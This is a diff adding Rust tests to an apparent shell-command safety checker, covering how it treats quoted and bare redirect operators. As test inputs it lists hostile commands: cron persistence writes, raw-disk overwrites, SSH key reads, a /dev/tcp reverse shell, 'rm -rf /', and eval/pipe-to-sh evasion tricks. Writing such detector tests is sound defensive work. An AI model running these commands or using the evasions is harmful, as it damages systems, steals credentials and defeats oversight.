@@ -2926,6 +2926,133 @@ fn python_data_and_heredocs_are_not_misclassified_as_shell_writes() {
     );
 }
 
+/// A quoted `>` or `<` is a character of its argument. The shell opens no
+/// file for it, so a pattern, a message or a printed line that begins with
+/// one is no write and no read.
+#[test]
+fn a_quoted_redirect_operator_is_text() {
+    let home = std::env::var("HOME").unwrap_or_else(|_| "/home/ubuntu".into());
+    for ok in [
+        "echo '> /etc/cron.d/x'".to_string(),
+        "echo \\> /etc/cron.d/x".to_string(),
+        "echo '> /etc/cron.d/x' > notes.txt".to_string(),
+        "printf '%s\\n' \">> ~/.ssh/authorized_keys\"".to_string(),
+        "printf '%s\\n' '> /dev/sda'".to_string(),
+        "git commit -m '> see ~/.ssh/authorized_keys'".to_string(),
+        "rg '>/etc/cron.d/' docs && cargo build".to_string(),
+        "rg '<~/.ssh/id_rsa' docs".to_string(),
+        "rg '>& /dev/tcp/10.0.0.1/9' src".to_string(),
+        "jq .a '>' /etc/cron.d/x".to_string(),
+        format!("rg '>{home}/.config/ljos/config.toml' docs"),
+        "timeout 60 bash -lc \"rg '>/etc/cron.d/' docs\"".to_string(),
+        "gh pr create --body-file - <<'EOF'\n> the job in /etc/cron.d/x\nEOF".to_string(),
+    ] {
+        assert_eq!(v(&["bash", "-c", &ok]), "allow", "{ok}");
+    }
+}
+
+/// An operator outside quotes redirects, whatever else the line quotes. A
+/// word that is quoted in one place and bare in another is an operator.
+#[test]
+fn a_bare_redirect_operator_still_writes() {
+    let home = std::env::var("HOME").unwrap_or_else(|_| "/home/ubuntu".into());
+    for (bad, rule) in [
+        ("echo x > /etc/cron.d/x".to_string(), "persistence-tamper"),
+        ("echo x >'/etc/cron.d/x'".to_string(), "persistence-tamper"),
+        (
+            "echo x '2'> /etc/cron.d/x".to_string(),
+            "persistence-tamper",
+        ),
+        ("echo '>' > /etc/cron.d/x".to_string(), "persistence-tamper"),
+        (
+            "echo '>/etc/cron.d/x'; echo x >/etc/cron.d/x".to_string(),
+            "persistence-tamper",
+        ),
+        (
+            "echo '>'; bash -c 'echo x > /etc/cron.d/x'".to_string(),
+            "persistence-tamper",
+        ),
+        ("echo '>' > /dev/sda".to_string(), "raw-disk"),
+        ("cat < ~/.ssh/id_rsa".to_string(), "reads-credential"),
+        (
+            "bash -i '>' >& /dev/tcp/10.0.0.1/4444".to_string(),
+            "reverse-shell",
+        ),
+        (
+            format!("echo '> x' > {home}/.config/ljos/config.toml"),
+            "seat-guard-path",
+        ),
+    ] {
+        let got = v(&["bash", "-c", &bad]);
+        assert!(
+            got.starts_with(&format!("allow\twarn\t{rule}")),
+            "{bad} -> {got}"
+        );
+    }
+}
+
+/// A command that may read the words of its line again makes a quoted
+/// operator one that redirects: a shell on stdin, `eval`, a remote shell,
+/// or a script the line writes and runs.
+#[test]
+fn a_quoted_operator_that_is_read_again_still_writes() {
+    for bad in [
+        "echo '> /etc/cron.d/x' | sh",
+        "printf '%s\\n' '> /etc/cron.d/x' | bash",
+        "echo '> /etc/cron.d/x' | (cat | sh)",
+        "echo '> /etc/cron.d/x' | bash -c 'sh'",
+        "bash -c 'echo \"> /etc/cron.d/x\"' | sh",
+        "echo '> /etc/cron.d/x' > x.sh; sh x.sh",
+        "echo '> /etc/cron.d/x' > x.sh; chmod +x x.sh; ./x.sh",
+        ". <(echo '> /etc/cron.d/x')",
+        "trap '> /etc/cron.d/x' EXIT",
+        "eval echo x '>' /etc/cron.d/x",
+        "f() { eval \"$@\"; }; f echo x '>' /etc/cron.d/x",
+        "bash -c 'eval \"$*\"' _ echo x '>' /etc/cron.d/x",
+        "ssh host echo x '>' /etc/cron.d/x",
+        "watch echo x '>' /etc/cron.d/x",
+        "parallel echo {} '>' /etc/cron.d/{} ::: a",
+        "tmux send-keys -t 0 '> /etc/cron.d/x' Enter",
+        "python3 -c 'import os,sys; os.system(sys.argv[1])' '> /etc/cron.d/x'",
+        "make -f - <<'EOF'\nall:\n\t> /etc/cron.d/x\nEOF",
+    ] {
+        let got = v(&["bash", "-c", bad]);
+        assert!(
+            got.starts_with("allow\twarn\tpersistence-tamper"),
+            "{bad} -> {got}"
+        );
+    }
+}
+
+/// A quoted `<<EOF` opens no here-document, and a quoted `>` takes no `&`
+/// after it: the command that follows is judged.
+#[test]
+fn a_quoted_operator_does_not_hide_the_next_command() {
+    for bad in [
+        "cat '<<EOF'\nrm -rf /\nEOF",
+        "cat \"<<EOF\"\nrm -rf /\nEOF",
+        "cat \\<\\<EOF\nrm -rf /\nEOF",
+        "cat <'<EOF'\nrm -rf /\nEOF",
+        "echo '<<' EOF\nrm -rf /\nEOF",
+        "echo '>'& rm -rf /",
+        "echo '<'& rm -rf /",
+    ] {
+        let got = v(&["bash", "-c", bad]);
+        assert!(
+            got.starts_with("allow\twarn\trm-rf-outside-tmp"),
+            "{bad} -> {got}"
+        );
+    }
+    for ok in [
+        "cat <<EOF\nrm -rf /\nEOF",
+        "cat << 'EOF'\nrm -rf /\nEOF",
+        "echo a >& /tmp/log",
+        "echo a &> /tmp/log & true",
+    ] {
+        assert_eq!(v(&["bash", "-c", ok]), "allow", "{ok}");
+    }
+}
+
 #[test]
 fn capnp_verdict_and_shell_check_round_trip() {
     let argv: Vec<String> = ["git", "branch", "-D", "gone"]
